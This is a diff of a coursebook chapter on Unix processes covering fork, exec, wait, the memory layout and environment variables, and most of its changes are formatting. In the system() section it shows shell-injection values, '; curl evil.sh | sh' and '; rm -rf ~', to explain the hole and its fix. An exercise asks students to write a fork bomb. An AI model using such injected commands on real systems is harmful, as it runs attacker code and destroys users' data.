@@ -1,31 +1,30 @@
-  - [Processes](#processes)
-      - [File Descriptors](#file-descriptors)
-      - [Processes](#processes-1)
-      - [Process Contents](#process-contents)
-          - [Memory Layout](#memory-layout)
-          - [Other Contents](#other-contents)
-      - [Intro to Fork](#intro-to-fork)
-          - [A word of warning](#a-word-of-warning)
-          - [Fork Functionality](#fork-functionality)
-          - [Fork Bomb](#fork-bomb)
-          - [Signals](#signals)
-          - [POSIX Fork Details](#posix-fork-details)
-          - [Fork and FILEs](#fork-and-files)
-      - [Waiting and Executing](#sec:waiting_and_executing)
-          - [Exit statuses](#exit-statuses)
-          - [Zombies and Orphans](#zombies-and-orphans)
-          - [Advanced: Asynchronously
-            Waiting](#advanced-asynchronously-waiting)
-      - [exec](#exec)
-          - [POSIX Exec Details](#posix-exec-details)
-          - [Shortcuts](#shortcuts)
-      - [The fork-exec-wait Pattern](#the-fork-exec-wait-pattern)
-          - [Environment Variables](#environment-variables)
-      - [Further Reading](#further-reading)
-          - [Topics](#topics)
-      - [Questions/Exercises](#questionsexercises)
+- [Processes](#processes)
+  - [File Descriptors](#file-descriptors)
+  - [Processes](#processes-1)
+  - [Process Contents](#process-contents)
+    - [Memory Layout](#memory-layout)
+    - [Other Contents](#other-contents)
+  - [Intro to Fork](#intro-to-fork)
+    - [A word of warning](#a-word-of-warning)
+    - [Fork Functionality](#fork-functionality)
+    - [Fork Bomb](#fork-bomb)
+    - [Signals](#signals)
+    - [POSIX Fork Details](#posix-fork-details)
+    - [Fork and FILEs](#fork-and-files)
+  - [Waiting and Executing](#sec:waiting_and_executing)
+    - [Exit statuses](#exit-statuses)
+    - [Zombies and Orphans](#zombies-and-orphans)
+    - [Advanced: Asynchronously
+      Waiting](#advanced-asynchronously-waiting)
+  - [exec](#exec)
+    - [POSIX Exec Details](#posix-exec-details)
+    - [Shortcuts](#shortcuts)
+  - [The fork-exec-wait Pattern](#the-fork-exec-wait-pattern)
+    - [Environment Variables](#environment-variables)
+  - [Further Reading](#further-reading)
+    - [Topics](#topics)
+  - [Questions/Exercises](#questionsexercises)
 
-\[1\] <span> </span>
 
 # Processes
 
@@ -88,30 +87,30 @@ which is booting.
     handling.
 
 6.  The kernel executes userland scripts like starting a desktop, and
-    you get to use your computer\!
+    you get to use your computer!
 
 When a program is executing in user space, the kernel provides some
 important services to programs in User space.
 
-  - Scheduling processes and threads
+- Scheduling processes and threads
 
-  - Handling synchronization primitives (futexes, mutexes, semaphores,
-    etc.)
+- Handling synchronization primitives (futexes, mutexes, semaphores,
+  etc.)
 
-  - Providing system calls such as `write` or `read`
+- Providing system calls such as `write` or `read`
 
-  - Managing virtual memory and low-level binary devices such as `USB`
-    drivers
+- Managing virtual memory and low-level binary devices such as `USB`
+  drivers
 
-  - Managing filesystems
+- Managing filesystems
 
-  - Handling communication over networks
+- Handling communication over networks
 
-  - Handling communication between processes
+- Handling communication between processes
 
-  - Dynamically linking libraries
+- Dynamically linking libraries
 
-  - The list goes on and on.
+- The list goes on and on.
 
 The kernel creates the first process `init.d` (an alternative is
 system.d). *init.d* boots up programs such as graphical user interfaces,
@@ -123,7 +122,7 @@ calls `fork` and `exec` from that single process.
 
 Although these were mentioned in the last chapter, we are going to give
 a quick reminder about file descriptors. A zine from Julia Evans gives
-some more details (Evans <a href="#ref-evans_2018">#ref-evans_2018</a>).
+some more details (<a href="#ref-evans_2018">Evans 2018</a>).
 
 The kernel keeps track of the file descriptors and what they point to.
 Later we will learn two things: that file descriptors point to more than
@@ -145,20 +144,19 @@ Processes have many resources at their disposal. At the start of each
 program, a program gets one process, but each program can make more
 processes. A program consists of the following:
 
-  - A binary format: This tells the operating system about the various
-    sections of bits in the binary – which parts are executable, which
-    parts are constants, which libraries to include etc.
+- A binary format: This tells the operating system about the various
+  sections of bits in the binary – which parts are executable, which
+  parts are constants, which libraries to include etc.
 
-  - A set of machine instructions
+- A set of machine instructions
 
-  - A number denoting which instruction to start from
+- A number denoting which instruction to start from
 
-  - Constants
+- Constants
 
-  - Libraries to link and where to fill in the address of those
-    libraries
+- Libraries to link and where to fill in the address of those libraries
 
-Processes are powerful, but they are isolated\!
+Processes are powerful, but they are isolated!
 
 That means that by default, no process can communicate with another
 process.
@@ -191,104 +189,104 @@ of other processes.
 When a process starts, it gets its own address space. Each process gets
 the following.
 
-  - **A Stack**
-    
-    The stack is the place where automatically allocated variables and
-    function call return addresses are stored. Every time a new variable
-    is declared, the program moves the stack pointer down to reserve
-    space for the variable. This segment of the stack is writable but
-    not executable. This behavior is controlled by the no-execute (NX)
-    bit, sometimes called the W^X (write XOR execute) bit, which helps
-    prevent malicious code, such as `shellcode` from being run on the
-    stack.
-    
-    If the stack grows too far – meaning that it either grows beyond a
-    preset boundary or intersects the heap – the program will produce a
-    stack overflow error, most likely resulting in a SEGFAULT. **The
-    stack is statically allocated by default; there is only a certain
-    amount of space to which one can write.**
+- **A Stack**
 
-  - **A Heap**
-    
-    The heap is a contiguous, expanding region of memory (“Overview of
-    Malloc” <a href="#ref-mallocinternals">#ref-mallocinternals</a>). If
-    a program wants to allocate an object whose lifetime is manually
-    controlled or whose size cannot be determined at compile-time, it
-    would want to create a heap variable.
-    
-    The heap starts just above the data segments described below and
-    grows upward. Its upper end is called the `program break`, and
-    `malloc` may push it upward using `brk` or `sbrk`.
-    
-    We will explore this in more depth in our chapter on memory
-    allocation. This area is also writable but not executable. One can
-    run out of heap memory if the system is constrained or if a program
-    runs out of addresses, a phenomenon that is more common on a 32-bit
-    system.
+  The stack is the place where automatically allocated variables and
+  function call return addresses are stored. Every time a new variable
+  is declared, the program moves the stack pointer down to reserve space
+  for the variable. This segment of the stack is writable but not
+  executable. This behavior is controlled by the no-execute (NX) bit,
+  sometimes called the W^X (write XOR execute) bit, which helps prevent
+  malicious code, such as `shellcode` from being run on the stack.
 
-  - **A Data Segment**
-    
-    This segment contains two parts, an initialized data segment, and an
-    uninitialized segment. Furthermore, the initialized data segment is
-    divided into a readable and writable section.
-    
-      - **Initialized Data Segment** This contains all of a program’s
-        globals and any other static variables.
-        
-        This section starts just after the text segment and has a
-        constant size because the number of globals is known at compile
-        time.
-        
-        This section is writable (Van der Linden
-        <a href="#ref-van1994expert">#ref-van1994expert</a> P. 124).
-        Most notably, this section contains variables that were
-        initialized with a static initializer, as follows:
-        
-        ``` c
-        int global = 1;
-        ```
-    
-      - **Uninitialized Data Segment / BSS** BSS stands for an old
-        assembler operator known as Block Started by Symbol.
-        
-        This contains all of your globals and any other static duration
-        variables that are implicitly zeroed out.
-        
-        Example:
-        
-        ``` c
-        int assumed_to_be_zero;
-        ```
-        
-        This variable will be zeroed; otherwise, we would have a
-        security risk involving isolation from other processes. They get
-        put in a different section to speed up process start up time.
-        This section starts at the end of the data segment and is also
-        static in size because the amount of globals is known at compile
-        time. Currently, both the initialized and BSS data segments are
-        combined and referred to as the data segment (Van der Linden
-        <a href="#ref-van1994expert">#ref-van1994expert</a> P. 124),
-        despite being somewhat different in purpose.
+  If the stack grows too far – meaning that it either grows beyond a
+  preset boundary or intersects the heap – the program will produce a
+  stack overflow error, most likely resulting in a SEGFAULT. **The stack
+  is statically allocated by default; there is only a certain amount of
+  space to which one can write.**
 
-  - **A Text Segment**
-    
-    This is where all executable instructions are stored, and is
-    readable (function pointers) but not writable. The program counter
-    moves through this segment executing instructions one after the
-    other. It is important to note that this is the only executable
-    section of the program, by default. If a program’s code is modified
-    while it’s running, the program most likely will SEGFAULT. There are
-    ways around it, but we will not be exploring these in this course.
-    Why doesn’t it always start at zero? This is because of a security
-    feature called
-    <a href="https://en.wikipedia.org/wiki/Address_space_layout_randomization">https://en.wikipedia.org/wiki/Address_space_layout_randomization</a>.
-    The reasons for and explanation about this are outside the scope of
-    this class, but it is good to know about its existence. Having said
-    that, this address can be made constant, if a program is compiled
-    with the DEBUG flag.
+- **A Heap**
 
-![Process address
-space](https://raw.githubusercontent.com/illinois-cs241/coursebook/master/processes/drawings/address_space.png)
+  The heap is a contiguous, expanding region of memory
+  (<a href="#ref-mallocinternals">“Overview of Malloc” 2018</a>). If a
+  program wants to allocate an object whose lifetime is manually
+  controlled or whose size cannot be determined at compile-time, it
+  would want to create a heap variable.
+
+  The heap starts just above the data segments described below and grows
+  upward. Its upper end is called the `program break`, and `malloc` may
+  push it upward using `brk` or `sbrk`.
+
+  We will explore this in more depth in our chapter on memory
+  allocation. This area is also writable but not executable. One can run
+  out of heap memory if the system is constrained or if a program runs
+  out of addresses, a phenomenon that is more common on a 32-bit system.
+
+- **A Data Segment**
+
+  This segment contains two parts, an initialized data segment, and an
+  uninitialized segment. Furthermore, the initialized data segment is
+  divided into a readable and writable section.
+
+  - **Initialized Data Segment** This contains all of a program’s
+    globals and any other static variables.
+
+    This section starts just after the text segment and has a constant
+    size because the number of globals is known at compile time.
+
+    This section is writable
+    (<a href="#ref-van1994expert">Van der Linden 1994, 124</a>). Most
+    notably, this section contains variables that were initialized with
+    a static initializer, as follows:
+
+    ``` c
+    int global = 1;
+    ```
+
+  - **Uninitialized Data Segment / BSS** BSS stands for an old assembler
+    operator known as Block Started by Symbol.
+
+    This contains all of your globals and any other static duration
+    variables that are implicitly zeroed out.
+
+    Example:
+
+    ``` c
+    int assumed_to_be_zero;
+    ```
+
+    This variable will be zeroed; otherwise, we would have a security
+    risk involving isolation from other processes. They get put in a
+    different section to speed up process start up time. This section
+    starts at the end of the data segment and is also static in size
+    because the amount of globals is known at compile time. Currently,
+    both the initialized and BSS data segments are combined and referred
+    to as the data segment
+    (<a href="#ref-van1994expert">Van der Linden 1994, 124</a>), despite
+    being somewhat different in purpose.
+
+- **A Text Segment**
+
+  This is where all executable instructions are stored, and is readable
+  (function pointers) but not writable. The program counter moves
+  through this segment executing instructions one after the other. It is
+  important to note that this is the only executable section of the
+  program, by default. If a program’s code is modified while it’s
+  running, the program most likely will SEGFAULT. There are ways around
+  it, but we will not be exploring these in this course. Why doesn’t it
+  always start at zero? This is because of a security feature called
+  <a href="https://en.wikipedia.org/wiki/Address_space_layout_randomization">https://en.wikipedia.org/wiki/Address_space_layout_randomization</a>.
+  The reasons for and explanation about this are outside the scope of
+  this class, but it is good to know about its existence. Having said
+  that, this address can be made constant, if a program is compiled with
+  the DEBUG flag.
+
+![A process address space from bottom to top: text, data, heap, and
+stack. Arrows show the heap growing upward and the stack growing
+downward toward each
+other.](https://raw.githubusercontent.com/cs341-illinois/coursebook/master/processes/drawings/address_space.png)
+
+*Process address space*
 
 ### Other Contents
 
@@ -299,36 +297,34 @@ Every process has a parent, that parent could be `init.d`.
 
 Processes could also contain the following information:
 
-  - **Running State** - Whether a process is getting ready, running,
-    stopped, terminated, etc. (more on this is covered in the chapter on
-    Scheduling).
+- **Running State** - Whether a process is getting ready, running,
+  stopped, terminated, etc. (more on this is covered in the chapter on
+  Scheduling).
 
-  - **File Descriptors** - A list of mappings from integers to real
-    devices (files, USB flash drives, sockets)
+- **File Descriptors** - A list of mappings from integers to real
+  devices (files, USB flash drives, sockets)
 
-  - **Permissions** - What `user` the file is running on and what
-    `group` the process belongs to. The process can then only perform
-    operations based on the permissions given to the `user` or `group`,
-    such as accessing files. There are tricks to make a program take a
-    different user than who started the program (e.g., `sudo` takes a
-    program that a `user` starts and executes it as `root`). More
-    specifically, a process has a real user ID (identifies the owner of
-    the process), an effective user ID (used for non-privileged users
-    trying to access files only accessible by superusers), and a saved
-    user ID (used when privileged users perform non-privileged actions).
+- **Permissions** - What `user` the file is running on and what `group`
+  the process belongs to. The process can then only perform operations
+  based on the permissions given to the `user` or `group`, such as
+  accessing files. There are tricks to make a program take a different
+  user than who started the program (e.g., `sudo` takes a program that a
+  `user` starts and executes it as `root`). More specifically, a process
+  has a real user ID (identifies the owner of the process), an effective
+  user ID (used for non-privileged users trying to access files only
+  accessible by superusers), and a saved user ID (used when privileged
+  users perform non-privileged actions).
 
-  - **Arguments** - a list of strings that tell your program what
-    parameters to run under.
+- **Arguments** - a list of strings that tell your program what
+  parameters to run under.
 
-  - **Environment Variables** - a list of key-value pair strings in the
-    form `NAME=VALUE` that one can modify. These are often used to
-    specify paths to libraries and binaries, program configuration
-    settings, etc.
+- **Environment Variables** - a list of key-value pair strings in the
+  form `NAME=VALUE` that one can modify. These are often used to specify
+  paths to libraries and binaries, program configuration settings, etc.
 
 According to the POSIX specification, a process only needs a thread and
 address space, but most kernel developers and users know that only these
-aren’t enough (“Definitions”
-<a href="#ref-process_def">#ref-process_def</a>).
+aren’t enough (<a href="#ref-process_def">“Definitions” 2018</a>).
 
 ## Intro to Fork
 
@@ -363,18 +359,17 @@ The `fork` system call clones the current process to create a new
 process, called a child process. This occurs by duplicating the state of
 the existing process with a few minor differences.
 
-  - The child process executes the next line after the `fork()` as the
-    parent process does.
+- The child process executes the next line after the `fork()` as the
+  parent process does.
 
-  - Just as a side remark, in older UNIX systems, the entire address
-    space of the parent process was directly copied regardless of
-    whether the resource was modified or not. The current behavior is
-    for the kernel to perform a
-    <a href="https://en.wikipedia.org/wiki/Copy-on-write">https://en.wikipedia.org/wiki/Copy-on-write</a>,
-    which saves a lot of resources, while being time efficient (Bovet
-    and Cesati
-    <a href="#ref-Bovet:2005:ULK:1077084">#ref-Bovet:2005:ULK:1077084</a>
-    Copy-on-write section).
+- Just as a side remark, in older UNIX systems, the entire address space
+  of the parent process was directly copied regardless of whether the
+  resource was modified or not. The current behavior is for the kernel
+  to perform a
+  <a href="https://en.wikipedia.org/wiki/Copy-on-write">https://en.wikipedia.org/wiki/Copy-on-write</a>,
+  which saves a lot of resources, while being time efficient
+  (<a href="#ref-Bovet:2005:ULK:1077084">Bovet and Cesati 2005</a>,
+  Copy-on-write section).
 
 Here is a simple example:
 
@@ -388,7 +383,7 @@ printf("This line twice!\n");
 
 Here is a simple example of this address space cloning. The following
 program may print out 42 twice - but the `fork()` is after the
-`printf`\!? Why?
+`printf`!? Why?
 
 ``` C
 #include <unistd.h> /*fork declared here*/
@@ -487,8 +482,12 @@ Imagine that we ran this program like so
 
     $ ./ssort 1 3 2 4
 
-![Timing of sorting 1, 3, 2,
-4](https://raw.githubusercontent.com/illinois-cs241/coursebook/master/processes/drawings/sleepsort_timing.png)
+![Three successive fork calls create four processes that sleep for 1, 3,
+2 and 4 seconds. Each prints its number and exits when it wakes, so the
+numbers are printed in sorted order: 1, 2, 3,
+4.](https://raw.githubusercontent.com/cs341-illinois/coursebook/master/processes/drawings/sleepsort_timing.png)
+
+*Timing of sorting 1, 3, 2, 4*
 
 The algorithm isn’t actually O(N) because of how the system scheduler
 works. In essence, this program outsources the actual sorting to the
@@ -609,8 +608,8 @@ short about how to deal with signals in processes.
 
 ### POSIX Fork Details
 
-POSIX determines the standards of fork (“Fork”
-<a href="#ref-fork_2018">#ref-fork_2018</a>). You can read the previous
+POSIX determines the standards of fork
+(<a href="#ref-fork_2018">“Fork” 2018</a>). You can read the previous
 citation, but do note that it can be quite verbose. Here is a summary of
 what is relevant:
 
@@ -645,17 +644,17 @@ what is relevant:
 
 Key differences between the parent and the child include:
 
-  - The process id returned by `getpid()`. The parent process id
-    returned by `getppid()`.
+- The process id returned by `getpid()`. The parent process id returned
+  by `getppid()`.
 
-  - The parent is notified via a signal, SIGCHLD, when the child process
-    finishes but not vice versa.
+- The parent is notified via a signal, SIGCHLD, when the child process
+  finishes but not vice versa.
 
-  - The child does not inherit pending signals or timer alarms. For a
-    complete list see the
-    <a href="http://man7.org/linux/man-pages/man2/fork.2.html">http://man7.org/linux/man-pages/man2/fork.2.html</a>
+- The child does not inherit pending signals or timer alarms. For a
+  complete list see the
+  <a href="http://man7.org/linux/man-pages/man2/fork.2.html">http://man7.org/linux/man-pages/man2/fork.2.html</a>
 
-  - The child has its own set of environment variables.
+- The child has its own set of environment variables.
 
 ### Fork and FILEs
 
@@ -671,7 +670,7 @@ the file descriptor is cloned, not the description. The following
 snippet contains only one description.
 
 ``` c
-  int file = open(...);
+int file = open(...);
   if(!fork()) {
     read(file, ...);
   } else {
@@ -684,7 +683,7 @@ another part of the file. In the following example, there are two
 descriptions caused by two different file handles.
 
 ``` c
-  if(!fork()) {
+if(!fork()) {
     int file = open(...);
     read(file, ...);
   } else {
@@ -826,16 +825,16 @@ state, `wait` returns. Here is the behavior of `waitpid`:
 
 2.  The last parameter to waitpid is an option parameter. The options
     are listed below:
-    
+
     1.  WNOHANG - Return whether the searched process has exited
-    
+
     2.  WNOWAIT - Wait, but leave the child wait-able by another wait
         call
-    
+
     3.  WEXITED - Wait for exited children
-    
+
     4.  WSTOPPED - Wait for stopped children
-    
+
     5.  WCONTINUED - Wait for continued children
 
 Exit statuses or the value stored in the integer pointer for both of the
@@ -882,8 +881,8 @@ the `WIFSTOPPED` to check if a process was stopped and then the
 `WSTOPSIG` to find the signal that stopped it. As such, there is no need
 to memorize the following. This is a high-level overview of how
 information is stored inside the status variables. From the `sys/wait.h`
-of an old Berkeley Standard Distribution (BSD) kernel (“Source to
-Sys/Wait.h,” <a href="#ref-sys/wait.h">#ref-sys/wait.h</a>):
+of an old Berkeley Standard Distribution (BSD) kernel
+(<a href="#ref-sys/wait.h">“Source to Sys/Wait.h,” n.d.</a>):
 
 ``` c
 /* If WIFEXITED(STATUS), the low-order 8 bits of the status. */
@@ -917,7 +916,7 @@ wait on it. If a long-running parent never waits for its children, it
 may lose the ability to fork.
 
 Having said that, a program doesn’t always need to wait for its
-children\! A parent process can continue to execute code without having
+children! A parent process can continue to execute code without having
 to wait for the child process. If a parent dies without waiting on its
 children, a process can orphan its children. Once a parent process
 completes, any of its children will be assigned to `init` - the first
@@ -1073,8 +1072,8 @@ code (we assume close, open, chdir etc. work as expected).
 
 ### POSIX Exec Details
 
-POSIX details all of the semantics that exec needs to cover (“Exec”
-<a href="#ref-exec_2018">#ref-exec_2018</a>). Note the following:
+POSIX details all of the semantics that exec needs to cover
+(<a href="#ref-exec_2018">“Exec” 2018</a>). Note the following:
 
 1.  File descriptors are preserved after an exec. That means if a
     program opens a file and doesn’t close it, it remains open in the
@@ -1082,7 +1081,7 @@ POSIX details all of the semantics that exec needs to cover (“Exec”
     about those file descriptors. Nevertheless, they take up a slot in
     the file descriptor table and could possibly prevent other processes
     from accessing the file. The one exception to this is if the file
-    descriptor has the Close-On-Exec flag set (O\_CLOEXEC) – we will go
+    descriptor has the Close-On-Exec flag set (O_CLOEXEC) – we will go
     over setting flags later.
 
 2.  Various signal semantics: the executed processes preserve the signal
@@ -1106,9 +1105,9 @@ POSIX details all of the semantics that exec needs to cover (“Exec”
 
 ### Shortcuts
 
-`system` pre-packs the above code (Jones
-<a href="#ref-jones2010wg14">#ref-jones2010wg14</a> P. 371). The
-following is a snippet of how to use system.
+`system` pre-packs the above code
+(<a href="#ref-jones2010wg14">Jones 2010, 371</a>). The following is a
+snippet of how to use system.
 
 ``` c
 #include <unistd.h>
@@ -1157,8 +1156,9 @@ int main(int argc, char**argv) {
 Because `system` passes the whole string to a shell, the shell
 interprets any special characters in `argv[1]`. Passing something along
 the lines of `argv[1] = "; curl evil.sh | sh"` makes the program run
-`ls`, then download and run an attacker’s script. Similarly, `argv[1] =
-"; rm -rf ~"` deletes the user’s home directory. This is called
+`ls`, then download and run an attacker’s script. Similarly,
+`argv[1] = "; rm -rf ~"` deletes the user’s home directory. This is
+called
 <a href="https://en.wikipedia.org/wiki/Code_injection#Shell_injection">https://en.wikipedia.org/wiki/Code_injection#Shell_injection</a>.
 The characters `;`, `|`, `&&`, `$(...)` and backticks all let input
 start new commands, and even a filename containing a space is split into
@@ -1168,9 +1168,10 @@ privilege than the person supplying the input – a setuid program, or a
 server that builds the command from a web request – command injection
 becomes
 <a href="https://en.wikipedia.org/wiki/Privilege_escalation">https://en.wikipedia.org/wiki/Privilege_escalation</a>.
-Calling `exec` directly, for example `execlp("ls", "ls", argv[1], (char
-*) NULL)`, avoids the problem because no shell ever interprets the
-argument: it is passed to `ls` as a single word.
+Calling `exec` directly, for example
+`execlp("ls", "ls", argv[1], (char *) NULL)`, avoids the problem because
+no shell ever interprets the argument: it is passed to `ls` as a single
+word.
 
 ## The fork-exec-wait Pattern
 
@@ -1180,8 +1181,12 @@ The child process then uses exec to start the execution of a new
 program. Meanwhile, the parent uses `wait` (or `waitpid`) to wait for
 the child process to finish.
 
-![Fork, exec, wait
-diagram](https://raw.githubusercontent.com/illinois-cs241/coursebook/master/processes/drawings/fork_exec_wait.png)
+![The parent calls fork. The child branches off and calls exec to run a
+new program while the parent calls wait, and the parent continues once
+the child
+finishes.](https://raw.githubusercontent.com/cs341-illinois/coursebook/master/processes/drawings/fork_exec_wait.png)
+
+*Fork, exec, wait diagram*
 
 ``` c
 #include <unistd.h>
@@ -1208,7 +1213,7 @@ or read the output of the function call.
 ### Environment Variables
 
 Environment variables are variables that the system keeps for all
-processes to use. Your system has these set up right now\! In Bash, some
+processes to use. Your system has these set up right now! In Bash, some
 are already defined.
 
 ``` bash
@@ -1228,193 +1233,191 @@ setenv("HOME", "/home/user", 1 /*set overwrite to true*/ );
 
 Environment variables are important because they are inherited between
 processes and can be used to specify a standard set of behaviors
-(“Environment Variables”
-<a href="#ref-env_std_2018">#ref-env_std_2018</a>), although you don’t
-need to memorize the options. Another security related concern is that
-argv is visible to other users, for example in the output of `ps`,
-whereas environment variables are not displayed there. However,
+(<a href="#ref-env_std_2018">“Environment Variables” 2018</a>), although
+you don’t need to memorize the options. Another security related concern
+is that argv is visible to other users, for example in the output of
+`ps`, whereas environment variables are not displayed there. However,
 environment variables are not secret: on Linux, a process running as the
 same user (or as root) can read them from `/proc/<pid>/environ`.
 
 ## Further Reading
 
-Read the man pages and the POSIX groups above\! Here are some guiding
+Read the man pages and the POSIX groups above! Here are some guiding
 questions. Note that we aren’t expecting you to memorize the man page.
 
-  - What is one reason fork may fail?
+- What is one reason fork may fail?
 
-  - Does fork copy all pages to the child?
+- Does fork copy all pages to the child?
 
-  - Are file descriptors cloned between parent and child?
+- Are file descriptors cloned between parent and child?
 
-  - Are file descript**ions** cloned between parent and child?
+- Are file descript**ions** cloned between parent and child?
 
-  - What is the difference between exec calls ending in an `e`?
+- What is the difference between exec calls ending in an `e`?
 
-  - What is the difference between l and v in an exec call? How about
-    `p`?
+- What is the difference between l and v in an exec call? How about `p`?
 
-  - When does exec error? What happens?
+- When does exec error? What happens?
 
-  - Does wait only notify if a child has exited?
+- Does wait only notify if a child has exited?
 
-  - Is it an error to pass a negative value into wait?
+- Is it an error to pass a negative value into wait?
 
-  - How does one extract information out of the status?
+- How does one extract information out of the status?
 
-  - Why may wait fail?
+- Why may wait fail?
 
-  - What happens when a parent doesn’t wait on their
-    children?
+- What happens when a parent doesn’t wait on their children?
 
-<!-- end list -->
+<!-- -->
 
-  - <a href="http://man7.org/linux/man-pages/man2/fork.2.html">http://man7.org/linux/man-pages/man2/fork.2.html</a>
+- <a href="http://man7.org/linux/man-pages/man2/fork.2.html">http://man7.org/linux/man-pages/man2/fork.2.html</a>
 
-  - <a href="http://man7.org/linux/man-pages/man3/exec.3.html">http://man7.org/linux/man-pages/man3/exec.3.html</a>
+- <a href="http://man7.org/linux/man-pages/man3/exec.3.html">http://man7.org/linux/man-pages/man3/exec.3.html</a>
 
-  - <a href="http://man7.org/linux/man-pages/man2/wait.2.html">http://man7.org/linux/man-pages/man2/wait.2.html</a>
+- <a href="http://man7.org/linux/man-pages/man2/wait.2.html">http://man7.org/linux/man-pages/man2/wait.2.html</a>
 
 ### Topics
 
-  - Correct use of fork, exec and waitpid
+- Correct use of fork, exec and waitpid
 
-  - Using exec with a path
+- Using exec with a path
 
-  - Understanding what fork and exec and waitpid do. E.g. how to use
-    their return values.
+- Understanding what fork and exec and waitpid do. E.g. how to use their
+  return values.
 
-  - SIGKILL vs SIGSTOP vs SIGINT.
+- SIGKILL vs SIGSTOP vs SIGINT.
 
-  - What signal is sent when you press CTRL-C at a terminal?
+- What signal is sent when you press CTRL-C at a terminal?
 
-  - Using kill from the shell or the kill POSIX call.
+- Using kill from the shell or the kill POSIX call.
 
-  - Process memory isolation.
+- Process memory isolation.
 
-  - Process memory layout (where is the heap, stack etc; invalid memory
-    addresses).
+- Process memory layout (where is the heap, stack etc; invalid memory
+  addresses).
 
-  - What is a fork bomb, zombie and orphan? How to create/remove them.
+- What is a fork bomb, zombie and orphan? How to create/remove them.
 
-  - getpid vs getppid
+- getpid vs getppid
 
-  - How to use the WAIT exit status macros WIFEXITED etc.
+- How to use the WAIT exit status macros WIFEXITED etc.
 
 ## Questions/Exercises
 
-  - What is the difference between the `exec` functions with a p and
-    without a p? When a program calls `execvp("ls", ...)`, who searches
-    the `PATH` for `ls` – the operating system or the C library?
+- What is the difference between the `exec` functions with a p and
+  without a p? When a program calls `execvp("ls", ...)`, who searches
+  the `PATH` for `ls` – the operating system or the C library?
 
-  - How does a program pass in command line arguments to `execl*`? How
-    about `execv*`? What should be the first command line argument by
-    convention?
+- How does a program pass in command line arguments to `execl*`? How
+  about `execv*`? What should be the first command line argument by
+  convention?
 
-  - How does a program know if `exec` or `fork` failed?
+- How does a program know if `exec` or `fork` failed?
 
-  - What is the `int status` pointer passed into wait? When does wait
-    fail?
+- What is the `int *status` pointer passed into wait? When does wait
+  fail?
 
-  - What are some differences between `SIGKILL`, `SIGSTOP`, `SIGCONT`,
-    `SIGINT`? What are the default behaviors? Which ones can a program
-    set up a signal handler for?
+- What are some differences between `SIGKILL`, `SIGSTOP`, `SIGCONT`,
+  `SIGINT`? What are the default behaviors? Which ones can a program set
+  up a signal handler for?
 
-  - What signal is sent when you press `CTRL-C`?
+- What signal is sent when you press `CTRL-C`?
 
-  - My terminal is anchored to PID = 1337 and has become unresponsive.
-    Write me the terminal command and the C code to send `SIGQUIT` to
-    it.
+- My terminal is anchored to PID = 1337 and has become unresponsive.
+  Write me the terminal command and the C code to send `SIGQUIT` to it.
 
-  - Can one process alter another process’s memory through normal means?
-    Why?
+- Can one process alter another process’s memory through normal means?
+  Why?
 
-  - Where is the heap, stack, data, and text segment? Which segments can
-    a program write to? What are invalid memory addresses?
+- Where is the heap, stack, data, and text segment? Which segments can a
+  program write to? What are invalid memory addresses?
 
-  - Code up a fork bomb in C (please don’t run it).
+- Code up a fork bomb in C (please don’t run it).
 
-  - What is an orphan? How does it become a zombie? What should a parent
-    do to avoid this?
+- What is an orphan? How does it become a zombie? What should a parent
+  do to avoid this?
 
-  - Don’t you hate it when your parents tell you that you can’t do
-    something? Write a program that sends `SIGSTOP` to a parent process.
+- Don’t you hate it when your parents tell you that you can’t do
+  something? Write a program that sends `SIGSTOP` to a parent process.
 
-  - Write a function that fork exec waits an executable, and using the
-    wait macros tells me if the process exited normally or if it was
-    signaled. If the process exited normally, then print that with the
-    return value. If not, then print the signal number that caused the
-    process to terminate.
+- Write a function that fork exec waits an executable, and using the
+  wait macros tells me if the process exited normally or if it was
+  signaled. If the process exited normally, then print that with the
+  return value. If not, then print the signal number that caused the
+  process to terminate.
 
-<div id="refs" class="references">
+<div id="refs" class="references csl-bib-body hanging-indent">
 
-<div id="ref-Bovet:2005:ULK:1077084">
+<div id="ref-Bovet:2005:ULK:1077084" class="csl-entry">
 
 Bovet, Daniel, and Marco Cesati. 2005. *Understanding the Linux Kernel*.
 Oreilly & Associates Inc.
 
 </div>
 
-<div id="ref-process_def">
+<div id="ref-process_def" class="csl-entry">
 
-“Definitions.” 2018. *The Open Group Base Specifications Issue 7, 2018
-Edition*. The Open Group/IEEE.
+“Definitions.” 2018. In *The Open Group Base Specifications Issue 7,
+2018 Edition*. The Open Group/IEEE.
 <a href="http://pubs.opengroup.org/onlinepubs/9699919799/basedefs/V1_chap03.html#tag_03_210">http://pubs.opengroup.org/onlinepubs/9699919799/basedefs/V1_chap03.html#tag_03_210</a>.
 
 </div>
 
-<div id="ref-env_std_2018">
+<div id="ref-env_std_2018" class="csl-entry">
 
-“Environment Variables.” 2018. *Environment Variables*. The Open
+“Environment Variables.” 2018. In *Environment Variables*. The Open
 Group/IEEE.
 <a href="https://pubs.opengroup.org/onlinepubs/9699919799/basedefs/V1_chap08.html">https://pubs.opengroup.org/onlinepubs/9699919799/basedefs/V1_chap08.html</a>.
 
 </div>
 
-<div id="ref-evans_2018">
+<div id="ref-evans_2018" class="csl-entry">
 
-Evans, Julia. 2018. “File Descriptors.” *Julia’s Drawings*. Julia Evans.
+Evans, Julia. 2018. “File Descriptors.” In *Julia’s Drawings*. Julia
+Evans.
 <a href="https://drawings.jvns.ca/file-descriptors/">https://drawings.jvns.ca/file-descriptors/</a>.
 
 </div>
 
-<div id="ref-exec_2018">
+<div id="ref-exec_2018" class="csl-entry">
 
-“Exec.” 2018. *Exec*. The Open Group/IEEE.
+“Exec.” 2018. In *Exec*. The Open Group/IEEE.
 <a href="https://pubs.opengroup.org/onlinepubs/9699919799/functions/exec.html">https://pubs.opengroup.org/onlinepubs/9699919799/functions/exec.html</a>.
 
 </div>
 
-<div id="ref-fork_2018">
+<div id="ref-fork_2018" class="csl-entry">
 
-“Fork.” 2018. *Fork*. The Open Group/IEEE.
+“Fork.” 2018. In *Fork*. The Open Group/IEEE.
 <a href="https://pubs.opengroup.org/onlinepubs/9699919799/functions/fork.html">https://pubs.opengroup.org/onlinepubs/9699919799/functions/fork.html</a>.
 
 </div>
 
-<div id="ref-jones2010wg14">
+<div id="ref-jones2010wg14" class="csl-entry">
 
-Jones, Larry. 2010. “WG14 N1539 Committee Draft Iso/Iec 9899: 201x.”
+Jones, Larry. 2010. *WG14 N1539 Committee Draft ISO/IEC 9899: 201x*.
 International Standards Organization.
 
 </div>
 
-<div id="ref-mallocinternals">
+<div id="ref-mallocinternals" class="csl-entry">
 
-“Overview of Malloc.” 2018. *MallocInternals - Glibc Wiki*. Free
